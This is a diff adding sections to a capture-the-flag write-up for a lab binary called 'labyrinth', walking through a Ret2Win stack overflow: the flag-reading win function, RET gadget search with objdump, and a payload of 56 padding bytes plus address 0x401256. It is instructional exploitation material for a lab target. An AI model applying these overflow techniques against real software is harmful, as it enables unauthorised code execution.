@@ -313,5 +313,91 @@ The function opens the flag file:
 
 
 
+```
+4012b0: mov esi,0x0
+4012b5: lea rdi,[rip+0xfba]
+4012c1: call open@plt
+```
+
+The filename is:
+
+```
+./flag.txt
+```
+
+It then reads the contents and prints them.
+
+This function provides the intended Ret2Win target.
+
+## 7. Finding RET Gadgets
+
+Inspect the available RET instructions:
+
+```
+objdump -d -M intel labyrinth | grep -B 2 -A 1 -E '\bret\b'
+```
+
+Several RET instructions are available.
+
+For this exploit, the function entry at:
+
+```
+0x401256
+```
+
+was selected.
+
+This skips the initial `push rbp` instruction and provides the required stack alignment for the tested exploit.
+
+## 8. Local Exploitation
+
+First, run the binary:
+
+```
+./labyrinth
+```
+
+Select the correct door:
+
+```
+>> 69
+```
+
+The program displays:
+
+```
+You are heading to open the door but you suddenly see something on the wall:
+
+"Fly like a bird and be free!"
+
+Would you like to change the door you chose?
+
+>>
+```
+
+This is the vulnerable input prompt.
+
+### 8.1 Constructing the Payload
+
+Payload structure:
+
+```
+A × 56 + escape_plan address
+```
+
+Parameters:
+
+|Parameter|Value|
+|---|---|
+|Door|`69`|
+|Offset|`56`|
+|Target|`0x401256`|
+|Architecture|AMD64|
+|Technique|Ret2Win|
+
+
+
+
+
 
 
